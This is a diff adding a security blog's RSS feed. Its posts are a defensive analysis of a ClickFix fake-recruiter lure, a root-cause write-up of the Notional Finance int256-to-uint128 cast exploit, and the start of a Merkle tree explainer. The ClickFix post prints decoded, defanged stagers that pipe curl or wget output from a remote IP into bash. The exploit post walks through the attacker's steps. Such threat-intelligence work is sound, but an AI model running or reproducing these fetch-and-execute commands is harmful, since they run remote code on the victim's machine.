@@ -1,0 +1,571 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
+  <channel>
+    <title>Ritik Agarwal — Writing</title>
+    <link>https://ritik-agarwal50.github.io/blog.html</link>
+    <atom:link href="https://ritik-agarwal50.github.io/feed.xml" rel="self" type="application/rss+xml"/>
+    <description>Exploit post-mortems, threat intel, cryptography, complexity theory and technical notes by Ritik Agarwal.</description>
+    <language>en-us</language>
+    <lastBuildDate>Thu, 17 Dec 2026 16:43:55 +0000</lastBuildDate>
+    <generator>tools/build_feed.py</generator>
+    <item>
+      <title>Fake Recruiter, Fake CAPTCHA, Real Command</title>
+      <link>https://ritik-agarwal50.github.io/posts/fake-recruiter-captcha-real-command.html</link>
+      <guid isPermaLink="true">https://ritik-agarwal50.github.io/posts/fake-recruiter-captcha-real-command.html</guid>
+      <pubDate>Sat, 14 Nov 2026 00:00:00 +0000</pubDate>
+      <description>Anatomy of a ClickFix lure impersonating Tangible Trade, from the look-alike domain and a real hCaptcha gate to a Base64 command that pipes straight into bash.</description>
+      <content:encoded><![CDATA[<p class="post-subtitle">Anatomy of a ClickFix lure impersonating Tangible Trade, from the recruiter email to the one-line stager</p>
+
+<h2 id="tldr">TL;DR</h2>
+<p>On November 11, 2026, I got an unsolicited Senior Software Engineer offer from careers@tangibletrade[.]org. I followed the trail instead of replying.</p>
+<p>What I found:</p>
+<ul>
+<li>A look-alike domain registered on November 7, about three and a half days before the email, that copies the pitch of a real crypto project (Tangible Trade, whose own site is tangible[.]trade).</li>
+<li>A genuine hCaptcha gate that also happens to keep automated scanners out.</li>
+<li>A second screen, <strong>Final Verification Step</strong>, telling Linux users to open a terminal and paste a Base64 command.</li>
+<li>A decoded stager that pulls a script from 64[.]204[.]80[.]251 and pipes it straight into bash.</li>
+</ul>
+<p>I never ran the command. I never retrieved the second stage, so I can't tell you what it installs. Everything below is labeled by how sure I am. All indicators in this post are defanged ([.] and hxxp). Please keep them that way when you share.</p>
+<h2 id="what-i-know-what-i-infer-what-i-dont">What I know, what I infer, what I don't</h2>
+<p><strong>Confirmed</strong> (I saw it with my own eyes or in a scan):</p>
+<ul>
+<li>The email passed SPF, DKIM and DMARC (policy: none) for tangibletrade[.]org.</li>
+<li>The site shows a real hCaptcha first, then a second screen telling the visitor to run a terminal command.</li>
+<li>The command decodes to a curl/wget pipe into bash, pointing at 64[.]204[.]80[.]251/346/346m.</li>
+<li>The domain was registered on November 7, 2026 (Dynadot), and its page copies the pitch of the real Tangible Trade project.</li>
+<li>The signature's social links point to the real project's X and LinkedIn pages, while the website link and the mailbox use the look-alike domain.</li>
+</ul>
+<p><strong>Likely</strong> (inference, not proof):</p>
+<ul>
+<li>The attacker owns tangibletrade[.]org: the mail was authenticated for it and sent through a hosting account tied to it, so this was not a spoofed message.</li>
+<li>The second screen is shown only after a valid captcha token, which is why scanners never see it.</li>
+<li>The page tailors its instructions to the visitor's OS (the steps I saw were written for Linux).</li>
+</ul>
+<p><strong>Unknown:</strong></p>
+<ul>
+<li>What stage two does.</li>
+<li>How the six-character code is validated, and whether the server checks it at all.</li>
+<li>Who is behind it. I'm not attributing this to anyone.</li>
+<li>Whether the persona behind the email also has a LinkedIn profile (the email thanks me for "connecting"), and whether the genuine Tangible Trade team knows about this.</li>
+</ul>
+<h2 id="timeline">Timeline</h2>
+<ul>
+<li><strong>Nov 7, 2026:</strong> domain registered at Dynadot (16:39 UTC, per whois). urlscan's "3d old" tag agrees.</li>
+<li><strong>Nov 9:</strong> TLS certificate issued (issuer shown as WR3, valid three months).</li>
+<li><strong>Nov 11:</strong> the recruiter email arrives (09:10 UTC, sent through Dynadot's hosted mail).</li>
+<li><strong>Nov 11:</strong> I scan the root URL on VirusTotal and the landing page and /trader-center on urlscan.</li>
+</ul>
+<p>The email landed about three and a half days after the domain was registered, and two days after its certificate was issued. That points to a domain set up for this campaign rather than a repurposed one, though I can't prove it.</p>
+<h2 id="1-the-email">1. The email</h2>
+<p>The subject was <strong>Senior Software Engineer Position</strong>. The sender, who presented as a co-founder and product manager, wrote from careers@tangibletrade[.]org. Gmail's details panel shows two lines that matter:</p>
+<ul>
+<li>mailed-by: tangibletrade[.]org</li>
+<li>signed-by: tangibletrade[.]org</li>
+</ul>
+<figure class="post-figure">
+  <img class="post-img" loading="lazy" src="https://ritik-agarwal50.github.io/assets/images/posts/fake-recruiter/figure-1.png" alt="Gmail details panel showing mailed-by and signed-by tangibletrade.org">
+  <figcaption>Figure 1: Gmail's details panel. Both mailed-by and signed-by show tangibletrade[.]org. Sender name and my address redacted.</figcaption>
+</figure>
+
+<p>That means SPF and DKIM both passed for the look-alike domain. This was not a forged message from the real company's infrastructure. Whoever sent it controls the mail setup for tangibletrade[.]org (it was sent from a Dynadot hosted-mail account). SPF and DKIM most likely came as defaults of that hosting package, so they say nothing about the sender's intent. They only mean Gmail had no reason to flag the message as spoofed.</p>
+<p>From the full headers:</p>
+<ul>
+<li>Sending server: sender195.webhost.dynadot[.]com (166[.]88[.]19[.]5), Dynadot's hosted-mail service</li>
+<li>SPF: pass for tangibletrade[.]org</li>
+<li>DKIM: two valid signatures, one for webhost.dynadot[.]com and one for tangibletrade[.]org (selector "default")</li>
+<li>DMARC: pass, with the published policy set to p=none (receivers are asked to take no action on failures)</li>
+<li>Received: 01:10 PST on Nov 11, 2026 (09:10 UTC)</li>
+</ul>
+<p>The domain and the mail come from the same provider: the domain is registered at Dynadot and the message went out through Dynadot's hosting. That gives one abuse contact for both.</p>
+<p>The body is two sentences with no link beyond the signature. It greets me by first name, thanks me for "connecting", says Tangible Trade is hiring a Senior Software Engineer, and invites me to reply. The "thanks for connecting" and "send me a message here" wording reads like a LinkedIn message pasted into an email.</p>
+<p>The email carries no attachment and no command, only an inline 400x400 image in the signature. The payload is reached only by visiting the site.</p>
+<p>The signature links to Website, LinkedIn and X. In the email's HTML, the Website link points to tangibletrade[.]org, while the <a href="https://www.linkedin.com/company/tangibletrade" target="_blank" rel="noopener">LinkedIn</a> and <a href="https://x.com/TangibleTrade" target="_blank" rel="noopener">X</a> links, which PitchBook also lists as the real project's profiles. The site's footer links to the same two. In other words, the sender borrowed the real company's social presence and paired it with a look-alike website and mailbox. The signature also gives a Chicago location, the same city PitchBook lists for the real company.</p>
+<figure class="post-figure">
+  <img class="post-img" loading="lazy" src="https://ritik-agarwal50.github.io/assets/images/posts/fake-recruiter/figure-2.png" alt="Email signature with co-founder title, careers@tangibletrade.org, Chicago address and social links">
+  <figcaption>Figure 2: The email signature (name and phone number redacted).</figcaption>
+</figure>
+
+<p>I'm deliberately not naming the sender. Names and titles in lures like this are often invented or borrowed from real people.</p>
+<h2 id="2-the-domain-and-the-page-it-clones">2. The domain and the page it clones</h2>
+<p>tangibletrade[.]org resolves to 199[.]36[.]158[.]100, an address in Fastly's network (AS54113). Whois shows it was registered on November 7, 2026 at 16:39 UTC through Dynadot, expiring in November 2027, on Dynadot's own nameservers, with the registrant redacted. urlscan's "3d old" tag agrees.</p>
+<p>The landing page is titled <strong>Tangible Trade | RWA Perp DEX</strong> and pitches synthetic perpetual swaps on real-world assets with up to 100x leverage. It has the full furniture of a real startup site: Features, Trader Center, About, Careers, a Launch App button, a footer with info@tangibletrade[.]org, and Terms, Privacy, Refund and Accessibility pages.</p>
+<p>The Careers link is the one that matters. It supplies the story for a recruiter email.</p>
+<figure class="post-figure">
+  <img class="post-img" loading="lazy" src="https://ritik-agarwal50.github.io/assets/images/posts/fake-recruiter/figure-3.png" alt="urlscan.io summary for tangibletrade.org showing 3d old tag and Fastly IP">
+  <figcaption>Figure 3: urlscan.io summary for tangibletrade[.]org: tagged "3d old", served from a Fastly IP, no classification.</figcaption>
+</figure>
+
+<p>The page is a React/Vite single-page app. Its build files are /assets/index-BZVvGsdw.js and /assets/index-DDVEuZ64.css. The hashed names identify this exact build, which makes them useful for finding sibling clones.</p>
+<p>The real project lives somewhere else. Its <a href="https://x.com/TangibleTrade" target="_blank" rel="noopener">X account</a>, posting since 2025, lists tangible[.]trade as its website, and its <a href="https://pitchbook.com/profiles/company/718318-27" target="_blank" rel="noopener">PitchBook profile</a> gives www[.]tangible[.]trade and a Chicago office. The real site, as indexed, uses the same headline and selling points as the clone (150+ price indexes, a roughly 10 ms index heartbeat) with a contact address at tangible[.]trade. I couldn't load it directly while writing this, so I'm relying on that indexed content. Taken together, tangibletrade[.]org looks like a copy of the real project's pitch on a domain registered days before my email.</p>
+<p>One more thing worth knowing: as of November 11, 2026, the <a href="https://www.builtinboston.com/company/tangible-trade" target="_blank" rel="noopener">Built In directory profile</a> for Tangible Trade is unclaimed, and its "View Website" button points to tangibletrade[.]org. Whatever the reason, the look-alike has already reached a third-party listing that job seekers use.</p>
+<p>A note on tangible[.]trade. I first assumed the bare domain was the project's site. It showed me a Wix placeholder saying the domain isn't connected to a site. The project's own listings point to the www host instead, so the bare domain is most likely just unconfigured. That is my reading, and the placeholder alone proves nothing about who owns the domain. I'm using the project's X profile and PitchBook listing, not that page, as my reference for the real project.</p>
+<figure class="post-figure">
+  <img class="post-img" loading="lazy" src="https://ritik-agarwal50.github.io/assets/images/posts/fake-recruiter/figure-4.png" alt="Wix placeholder page for tangible.trade saying the domain is not connected to a site">
+  <figcaption>Figure 4: tangible[.]trade, the domain I first assumed was the project's site, showing a Wix "not connected" placeholder.</figcaption>
+</figure>
+
+<h2 id="3-the-gate-a-real-hcaptcha-that-filters-scanners">3. The gate: a real hCaptcha that filters scanners</h2>
+<p>Visiting /trader-center shows a blurred page with a "Verify you are human" modal. The widget is a real hCaptcha. The iframe loads from newassets.hcaptcha.com with the sitekey e0d4e82e-ad24-4c80-87fa-1e9e32fc5e56, and the host parameter is tangibletrade[.]org.</p>
+<p>Two consequences:</p>
+<ol>
+<li>It builds trust. Most people have solved a hCaptcha a thousand times.</li>
+<li>It keeps scanners out. An automated scan can't solve it. urlscan captured only the modal, and the scan shows no request to the payload server. The command screen exists on the other side of the captcha.</li>
+</ol>
+<p>Sitekeys are public by design, so publishing it is safe. It is tied to an hCaptcha account, which gives hCaptcha a way to act on whoever registered it.</p>
+<p>Both urlscan and Google Safe Browsing returned "No classification". For a three-day-old domain, that is expected. It is not evidence the site is safe.</p>
+<figure class="post-figure">
+  <img class="post-img" loading="lazy" src="https://ritik-agarwal50.github.io/assets/images/posts/fake-recruiter/figure-5.png" alt="urlscan summary for /trader-center showing Verify you are human modal, hCaptcha and Cloudflare Bot Management">
+  <figcaption>Figure 5: urlscan.io summary for /trader-center: a "Verify you are human" modal, hCaptcha and Cloudflare Bot Management detected, no classification.</figcaption>
+</figure>
+
+<h2 id="4-the-final-verification-step">4. The Final Verification Step</h2>
+<p>I solved the captcha manually. Instead of the Trader Center, I got a second screen titled <strong>Final Verification Step</strong>, with an hCaptcha-branded footer. It tells the visitor to:</p>
+<ol>
+<li>Open a terminal (press the Super key, type "Terminal", "Command" or "Shell", press Enter).</li>
+<li>Press Ctrl + Shift + V to paste a command shown on the page.</li>
+<li>Press Enter.</li>
+</ol>
+<p>Below the command sit six empty boxes labeled "Enter the code shown in your terminal."</p>
+<p>The steps are written for a Linux desktop (Super key, Ctrl+Shift+V). A Windows-targeted ClickFix page would say Win+R and Ctrl+V. That suggests the page adapts to the visitor's OS. I only saw the Linux version, so treat that as an inference.</p>
+<p>No real CAPTCHA asks you to open a terminal. That is the whole tell.</p>
+<figure class="post-figure">
+  <img class="post-img" loading="lazy" src="https://ritik-agarwal50.github.io/assets/images/posts/fake-recruiter/figure-6.png" alt="Final Verification Step screen with a Base64 command and six code-entry boxes">
+  <figcaption>Figure 6: The "Final Verification Step" screen shown after solving the hCaptcha at tangibletrade[.]org/trader-center: a Base64 command ending in | base64 -d | bash, a Copy button and six boxes for the code.</figcaption>
+</figure>
+
+<h2 id="5-what-the-command-does">5. What the command does</h2>
+<p>The command on screen starts with <code>echo '</code> followed by a long Base64 string beginning <code>IyEvYmluL2Jhc2gK...</code>. The visible end of the command is <code>| base64 -d | bash</code>, so pasting it would decode and run the script in one step. I decoded the string as text instead, without executing anything. Below is the result, reformatted for readability and defanged:</p>
+<pre><code class="language-bash">#!/bin/bash
+
+echo '
+CODE: 299C4E' &amp;&amp; (
+  curl -s hxxp://64[.]204[.]80[.]251/346/346m ||
+  wget -qO- hxxp://64[.]204[.]80[.]251/346/346m
+) | bash
+</code></pre>
+<p>What that means:</p>
+<ul>
+<li><strong>A stager.</strong> It does nothing harmful by itself. It runs whatever the remote server returns.</li>
+<li><strong>Fallback logic.</strong> curl first, then wget, so it works on most Linux systems.</li>
+<li><strong>Nothing touches disk and you never see it first.</strong> The response goes straight into bash.</li>
+<li><strong>The server controls the outcome.</strong> The content can change over time or per visitor.</li>
+<li><strong>The CODE: line is the social-engineering layer.</strong> It prints a code that the victim is then asked to type back into the six boxes. That makes the step feel like a real verification, and it likely tells the server that someone ran the command. It differs between visits (see below), so it is generated per visit or session. I haven't confirmed how, or whether, the server checks it. Other ClickFix campaigns use fake confirmation codes for the same reason: they create a feeling of a completed, legitimate process.</li>
+</ul>
+<p>The Base64 encoding hides the URL from a casual look. It isn't protection, only a delay.</p>
+<p>SHA-256 of the Base64 string as copied:</p>
+<ul>
+<li><code>4a6aa01a42600d33f26349df51fead49abe6a0cc60ce1b02484144b713b90d8c</code></li>
+</ul>
+<p>SHA-256 of the decoded script (original bytes, before my reformatting):</p>
+<ul>
+<li><code>adbc98f58923d43289d515aecd0f0567d485bd3ce38c973ba929cec846330123</code></li>
+</ul>
+<p>Further captures. A second Base64 string from the same page decodes to the same stager, with two differences: the printed code is CODE: 068F54 instead of 299C4E, and the echo now runs after the download instead of before it. The payload URL is identical.</p>
+<pre><code class="language-bash">#!/bin/bash
+
+( curl -s hxxp://64[.]204[.]80[.]251/346/346m || wget -qO- hxxp://64[.]204[.]80[.]251/346/346m ) | bash; echo 'CODE: 068F54'
+</code></pre>
+<p>Across three captures the code is different every time, so it changes between visits and the page does not serve one fixed command. This capture is defanged here like the first.</p>
+<p>SHA-256 of the second Base64 string:</p>
+<ul>
+<li><code>31bd5b22bd4b8840eedd8c38d82cad7b758475752b90afb3762e9224749ce07d</code></li>
+</ul>
+<p>SHA-256 of the second decoded script:</p>
+<ul>
+<li><code>37d2df7c1723535dbb76924c6dd97bfd9eac973baacbf590fe59afd6c6f9145e</code></li>
+</ul>
+<p>A third string, captured when I visited the page again, has the same stager with yet another code:</p>
+<pre><code class="language-bash">#!/bin/bash
+
+( curl -s hxxp://64[.]204[.]80[.]251/346/346m || wget -qO- hxxp://64[.]204[.]80[.]251/346/346m ) | bash; echo 'CODE: 726617'
+</code></pre>
+<p>SHA-256 of the third Base64 string:</p>
+<ul>
+<li><code>3f141635dd935f5d435898171cdef59b57fef8ddd7bdb61a8bad740b26290f2b</code></li>
+</ul>
+<p>SHA-256 of the third decoded script:</p>
+<ul>
+<li><code>fc0e9955cac5b6d1902003ead77a06c1d70e76c5b5f295a6af301e9533c8aaa1</code></li>
+</ul>
+<h2 id="6-did-i-check-the-payload-server">6. Did I check the payload server?</h2>
+<p>I submitted hxxp://64[.]204[.]80[.]251/ to VirusTotal. It returned HTTP 200, an empty 0-byte response, and 0/93 detections. I would not read that as clean:</p>
+<ul>
+<li>I scanned the root, not the /346/346m path that matters.</li>
+<li>Brand-new infrastructure usually has no reputation yet.</li>
+<li>Droppers often serve the real payload only to curl and wget clients, or only to specific victims, and show scanners nothing.</li>
+</ul>
+<figure class="post-figure">
+  <img class="post-img" loading="lazy" src="https://ritik-agarwal50.github.io/assets/images/posts/fake-recruiter/figure-7.png" alt="VirusTotal report showing HTTP 200, empty response, and 0 detections">
+  <figcaption>Figure 7: VirusTotal report for hxxp://64[.]204[.]80[.]251/ (the root, not the payload path): HTTP 200, empty response, 0/93.</figcaption>
+</figure>
+
+<p>I did not fetch or analyze the second stage. That is a deliberate limit, and the reason this post stops where it does.</p>
+<h2 id="7-indicators-of-compromise">7. Indicators of compromise</h2>
+<p>All defanged.</p>
+<p><strong>Domains and URLs:</strong></p>
+<ul>
+<li>tangibletrade[.]org</li>
+<li>tangibletrade[.]org/trader-center</li>
+<li>tangibletrade[.]org/careers</li>
+<li>hxxp://64[.]204[.]80[.]251/346/346m</li>
+</ul>
+<p><strong>IPs:</strong></p>
+<ul>
+<li>64[.]204[.]80[.]251 (payload server)</li>
+<li>199[.]36[.]158[.]100 (front-end, Fastly)</li>
+<li>166[.]88[.]19[.]5 (mail sender: sender195.webhost.dynadot[.]com, Dynadot hosted mail)</li>
+</ul>
+<p><strong>Email:</strong></p>
+<ul>
+<li>careers@tangibletrade[.]org</li>
+<li>info@tangibletrade[.]org (listed on the site)</li>
+<li>DKIM signatures: d=tangibletrade[.]org and d=webhost.dynadot[.]com, selector "default"</li>
+</ul>
+<p><strong>Page artifacts:</strong></p>
+<ul>
+<li>hCaptcha sitekey: e0d4e82e-ad24-4c80-87fa-1e9e32fc5e56</li>
+<li>Build files: /assets/index-BZVvGsdw.js, /assets/index-DDVEuZ64.css</li>
+<li>Command markers (different on each capture): CODE: 299C4E, CODE: 068F54, CODE: 726617</li>
+</ul>
+<p><strong>Behavior:</strong></p>
+<ul>
+<li>Fake "Final Verification Step" asking the visitor to paste a Base64 command into a terminal, followed by a six-box code entry</li>
+<li>curl ... || wget ... | bash stager</li>
+</ul>
+<p><strong>Registration (whois):</strong></p>
+<ul>
+<li>Registrar: Dynadot Inc (IANA ID 472)</li>
+<li>Created: 2026-11-07T16:39:39Z, expires 2027-11-07</li>
+<li>Nameservers: ns1.dyna-ns[.]net, ns2.dyna-ns[.]net</li>
+<li>Registrant: redacted</li>
+</ul>
+<h2 id="8-not-an-isolated-case">8. Not an isolated case</h2>
+<p>This is not a new idea. <a href="https://moonlock.com/fake-vcs-target-crypto-talent-clickfix-campaign" target="_blank" rel="noopener">Moonlock Lab</a> documented a campaign where fake venture-capital personas approach Web3 professionals on LinkedIn and funnel them to a fake CAPTCHA that has them run clipboard commands in a terminal. Sekoia described <a href="https://www.sekoia.com/blog/clickfake-interview-campaign-by-lazarus" target="_blank" rel="noopener">ClickFake Interview</a>, in which fake or impersonated crypto companies use fake job interview sites and ClickFix to install backdoors on job seekers.</p>
+<p>The U.S. Federal Trade Commission has warned about the same trick. Its June 2026 consumer alert, <a href="https://consumer.ftc.gov/consumer-alerts/2026/06/how-spot-captcha-scam" target="_blank" rel="noopener">How to spot a CAPTCHA scam</a>, describes fake CAPTCHAs that tell visitors to enter a series of key commands (its example is Windows + R, then Ctrl + V, then Enter) and so paste and run hidden malware. Once it's on the device, the FTC says, scammers can quickly steal email logins, mobile banking credentials and any other information they can reach. Its plain point is that a real CAPTCHA never asks you to run commands on your device. The page I found is the Linux version of the same idea: the Super key, a terminal and Ctrl + Shift + V.</p>
+<p>I am not attributing this campaign to any group. Nothing I collected links it to them. The tactic is cheap, copyable and everywhere. What this case shows is the same playbook aimed at security and crypto people, with a real project's identity as costume.</p>
+<h2 id="the-takeaway">The takeaway</h2>
+<p>The giveaway wasn't the email, which was polished and properly authenticated. It wasn't the website, which was a convincing clone. It was one instruction: <strong>open a terminal and paste this.</strong> No legitimate verification will ever ask you to do that. If a page reaches for your terminal, close it. If something has already run, the <a href="https://consumer.ftc.gov/consumer-alerts/2026/06/how-spot-captcha-scam" target="_blank" rel="noopener">FTC's advice</a> is to disconnect from the internet, run a security scan to remove the malware, and change your passwords and turn on two-factor authentication from a different device. If you've seen this domain, this IP, or the same page layout under another brand, I'd like to hear from you.</p>
+<p>Stay curious. Verify before you execute.</p>
+<p><em>Originally published on <a href="https://www.linkedin.com/pulse/fake-recruiter-captcha-real-command-ritik-agarwal-ae8rf/" target="_blank" rel="noopener">LinkedIn</a>.</em></p>]]></content:encoded>
+    </item>
+    <item>
+      <title>The Debt That Became Zero: Inside the Notional Finance Exploit</title>
+      <link>https://ritik-agarwal50.github.io/posts/notional-finance-exploit.html</link>
+      <guid isPermaLink="true">https://ritik-agarwal50.github.io/posts/notional-finance-exploit.html</guid>
+      <pubDate>Tue, 15 Sep 2026 00:00:00 +0000</pubDate>
+      <description>Root-cause analysis of the Notional Finance exploit: how an unchecked int256 to uint128 cast collapsed negative fCash debt to zero and drained $1.73M.</description>
+      <content:encoded><![CDATA[<p>On September 4, 2026, Notional Finance was attacked, resulting in a loss of approximately $1.73 million. All it took was one unsafe cast to exploit it.</p>
+<h3 id="context">Context</h3>
+<p>Before looking at the exploit, it helps to understand four concepts used throughout the analysis:</p>
+<ul>
+<li><strong>fCash:</strong> Notional uses fCash to represent cash claims and liabilities at a specific maturity. A cash receiver holds a positive fCash balance, while a cash payer holds a negative balance.</li>
+</ul>
+<pre><code class="language-text">Receiver: +X fCash
+Payer:    -X fCash
+</code></pre>
+<ul>
+<li>
+<p><strong>Portfolio:</strong> Notional records these positions in a Portfolio. Each position contains information such as the currency, maturity, asset type, and balance.</p>
+</li>
+<li>
+<p><strong>Free collateral:</strong> Notional uses a free collateral check to determine whether an account can safely create or modify a position. The protocol aggregates an account's assets and liabilities and converts them into a common value for the risk calculation.</p>
+</li>
+</ul>
+<hr />
+<h3 id="root-cause">Root Cause</h3>
+<p>The core issue behind the exploit lives in <code>ExchangeRate._convertToETH()</code>:</p>
+<pre><code class="language-solidity">function _convertToETH(
+    Rate memory er,
+    uint256 baseDecimals,
+    int256 balance
+) internal view returns (int256) {
+    uint256 rate = _fetchExchangeRate(er, true);
+    uint128 absBalance = uint128(balance.abs());
+    int256 result = int256(
+        SafeCast.toUint128(rate
+            .mul(absBalance)
+            .mul(baseDecimals)
+            .div(Common.DECIMALS)
+            .div(er.rateDecimals)
+        )
+    );
+    return balance &gt; 0 ? result : result.neg();
+}
+</code></pre>
+<p>In this exploit, the attacker first created two liquidity positions with the same payer, with amounts of <code>1</code> and <code>uint128.max</code>. Adding the two liabilities together produces exactly <code>2^128</code>. Payments by the payer are recorded as negative values in the risk calculation.</p>
+<p>The liability reaches exactly <code>-2^128</code>, which is representable as an <code>int256</code>. <code>_convertToETH()</code> takes its absolute value, producing <code>2^128</code>, and then narrows that value to <code>uint128</code>. Since <code>2^128</code> is outside the range of <code>uint128</code>, the conversion truncates the value to <code>0</code>. The <code>mintfCashPair</code> function has a check requiring the payer's free collateral to be greater than or equal to zero. Because the overflow makes the result <code>0</code>, that check passes — allowing an account without sufficient assets to cover its liabilities to still establish the position.</p>
+<hr />
+<h3 id="step-by-step-analysis">Step-by-Step Analysis</h3>
+<ol>
+<li>In the transaction (<code>0xe1589a19fe742f0d553889214abade69551fe944acffac014c28cc07b325d60a</code>), the attacker deployed multiple contracts and called <code>setApprovalForAll</code>. The attacker also fetched the maturity dates of two cash markets in advance and precalculated the values of the three <code>AssetId</code>s that would be used in the next operations.</li>
+</ol>
+<p>You can inspect the complete execution trace here: <a href="https://app.blocksec.com/phalcon/explorer/tx/eth/0xe1589a19fe742f0d553889214abade69551fe944acffac014c28cc07b325d60a?line=78" target="_blank" rel="noopener">Phalcon Trace</a></p>
+<ol start="2">
+<li>
+<p>After deploying the contracts, the attacker called <code>safeTransferFrom</code> on the ERC1155 Trade contract to mint fCash with an amount of 1. The corresponding bond asset had a <code>cashGroupId</code> of 2 and a timestamp of 1,788,480,000. This call to <code>mintfCash</code> internally invokes <code>upsertAsset()</code>, which updates the liability and expected income for both the attacker's address and the receiving address.</p>
+</li>
+<li>
+<p>Once the pair is minted, the portfolio immediately calls the <code>freeCollateral</code> function on the attacker's contract. The value of the first mint (1) converts to ETH at the current exchange rate precision as effectively zero after rounding down, so the check passes.</p>
+</li>
+<li>
+<p>The attacker repeats step 2, but this time mints an amount of <code>uint128.max</code>. The corresponding bond asset again has a <code>cashGroupId</code> of 2, but a different timestamp of 1,796,256,000. Crucially, the attacker used two different maturity dates for the bond assets. This prevents the two notional amounts from being aggregated into the same portfolio entry. If they shared the same maturity, the amounts would be added directly during portfolio aggregation, causing the SafeMath addition to revert:</p>
+</li>
+</ol>
+<pre><code class="language-solidity">} else if (!isCounterparty) {
+    // If the asset types match, then just aggregate the notional amounts.
+    portfolio[index].notional = notional.add(asset.notional); // &lt;------
+</code></pre>
+<ol start="5">
+<li>After step 4, <code>mintfCash</code> internally calls <code>freeCollateral</code> again to calculate the net collateral position and confirm it's greater than or equal to 0:</li>
+</ol>
+<pre><code class="language-solidity">(int256 fc, /* int256[] memory */, /* int256[] memory */) = freeCollateral(payer);
+require(fc &gt;= 0, &quot;5&quot;);
+</code></pre>
+<p><code>freeCollateral</code> calls <code>freeCollateralView</code>, which calls <code>_freeCollateral</code>, which calls <code>getRequirements</code> in the <code>RiskFramework</code> contract. This function sums the total liability from the two mints for the payer's address:</p>
+<pre><code class="language-solidity">for (uint256 j; j &lt; ladders[i].cashLadder.length; j++) {
+    int256 netfCash = ladders[i].cashLadder[j];
+    if (netfCash &gt; 0) {
+        uint32 maturity = initialMaturity + cashGroups[i].maturityLength * uint32(j);
+        // If netfCash value is positive here then we have to haircut it.
+        netfCash = _calculateReceiverValue(netfCash, maturity, blockTime, fCashHaircut, fCashMaxHaircut);
+    }
+
+    requirements[i].netfCashValue = requirements[i].netfCashValue.add(netfCash);
+}
+</code></pre>
+<p>This produces a final result of <code>-2^128</code>. Inside <code>_freeCollateral</code>, this value is passed on to be converted into ETH:</p>
+<pre><code class="language-solidity">// inside _freeCollateral():
+int256[] memory ethBalances = Escrow().convertBalancesToETH(balances); // &lt;----
+</code></pre>
+<p><code>convertBalancesToETH</code> loops over each currency's balance and, for negative amounts, hands them to <code>_convertToETH</code>:</p>
+<pre><code class="language-solidity">// inside convertBalancesToETH(), for each negative currency balance:
+results[i] = ExchangeRate._convertToETH(er, baseDecimals, amounts[i], true); // &lt;----
+</code></pre>
+<p>Looking at <code>_convertToETH</code>, it takes the absolute value of the balance, then force-converts that 256-bit value down to 128 bits. Since the total liability is exactly <code>-2^128</code>, taking the absolute value yields <code>2^128</code> exactly and converting that value to a uint128 results in 0:</p>
+<pre><code class="language-solidity">function _convertToETH(
+    Rate memory er,
+    uint256 baseDecimals,
+    int256 balance,
+    bool buffer
+) internal view returns (int256) {
+    uint256 rate = _fetchExchangeRate(er, false);
+    uint128 absBalance = uint128(balance.abs()); // &lt;--------
+    int256 result = int256(
+        SafeCast.toUint128(rate
+            .mul(absBalance)
+            .mul(buffer ? er.buffer : Common.DECIMALS)
+            .div(er.rateDecimals)
+            .div(baseDecimals)
+        )
+    );
+    return balance &gt; 0 ? result : result.neg();
+}
+</code></pre>
+<p>This means the protocol wrongly treats the free collateral position as <code>0</code> — and therefore healthy — which lets the final check in <code>mintfCash</code> pass.</p>
+<ol start="6">
+<li>
+<p>The receiving contract splits its position across two other contracts, triggering two more <code>safeTransferFrom</code> calls into <code>mintfCashPair</code>. The second of these contracts becomes the payer in that new mint operation, carrying the huge liability obtained in the previous step. The risk calculation treats it as a legitimate claim and passes the collateral check, letting this contract obtain a receiver fCash position that converts into real cash on maturity.</p>
+</li>
+<li>
+<p>In a second, profit-taking transaction, the attacker's holding position from the previous transaction settles, increasing the cash balance of the assets. The attacker then calls the withdraw function to pull out the assets and realize the profit.</p>
+</li>
+</ol>
+<p>The second transaction, where the position is settled and the resulting assets are withdrawn, can be inspected here: <a href="https://app.blocksec.com/phalcon/explorer/tx/eth/0xc3f3e318f7ab2d0daaba59e6ec901d25d1fe8a89aafe2b2b62e3b9aee1a24efa" target="_blank" rel="noopener">Phalcon Trace</a></p>]]></content:encoded>
+    </item>
+    <item>
+      <title>Timber Merkle Tree: Structure, Optimization, and Verification</title>
+      <link>https://ritik-agarwal50.github.io/posts/timber-merkle-tree.html</link>
+      <guid isPermaLink="true">https://ritik-agarwal50.github.io/posts/timber-merkle-tree.html</guid>
+      <pubDate>Fri, 04 Sep 2026 00:00:00 +0000</pubDate>
+      <description>How incremental Merkle trees keep an append-only cryptographic root on-chain using frontier node caching, zero-hash precomputation and Solidity membership proofs.</description>
+      <content:encoded><![CDATA[<p>The Timber Merkle Tree is an optimized variation of a Merkle tree designed to reduce on-chain storage while retaining verifiable integrity. It stores selected data on-chain and emits the remaining data as events for off-chain indexing.</p>
+<p>This balances security and scalability: the chain keeps the data needed to commit to the tree, while an off-chain store can retain the nodes needed to construct proofs.</p>
+<h2 id="what-is-a-timber-merkle-tree">What Is a Timber Merkle Tree?</h2>
+<p>A normal Merkle tree represents a collection of data as a single root hash. Each leaf is a hash of data, and every internal node is computed by hashing its two child nodes.</p>
+<p>In a Timber Merkle Tree, not every node is persisted in contract storage. Nodes outside the on-chain frontier can be emitted as events and indexed off-chain, while the frontier and Merkle root remain on-chain.</p>
+<h2 id="key-components">Key Components</h2>
+<h3 id="leaf-nodes">Leaf nodes</h3>
+<p>Leaves are hashes of the underlying data, such as transactions. In the diagram below, <code>L1</code>, <code>L3</code>, and <code>L4</code> are emitted as events for off-chain storage, while <code>L2</code> is retained on-chain as part of the frontier.</p>
+<h3 id="internal-nodes">Internal nodes</h3>
+<p>An internal node is calculated by concatenating and hashing two child nodes:</p>
+<p><code>Hash(1-2) = Hash(L1 || L2)</code></p>
+<p>Only the internal nodes on the frontier need to be stored in the contract. In this example, the left branch is retained on-chain while the <code>Hash(3-4)</code> branch is emitted for off-chain indexing.</p>
+<h3 id="frontier">Frontier</h3>
+<p>The frontier is the set of nodes the contract stores so it can efficiently update the tree as new leaves are added. Keeping this compact set on-chain reduces storage costs compared with persisting every leaf and every intermediate hash.</p>
+<h3 id="merkle-root">Merkle root</h3>
+<p>The Merkle root is stored on-chain and commits to the full tree. It is the cryptographic anchor that lets a verifier check whether off-chain data belongs to the committed structure.</p>
+<h2 id="structure">Structure</h2>
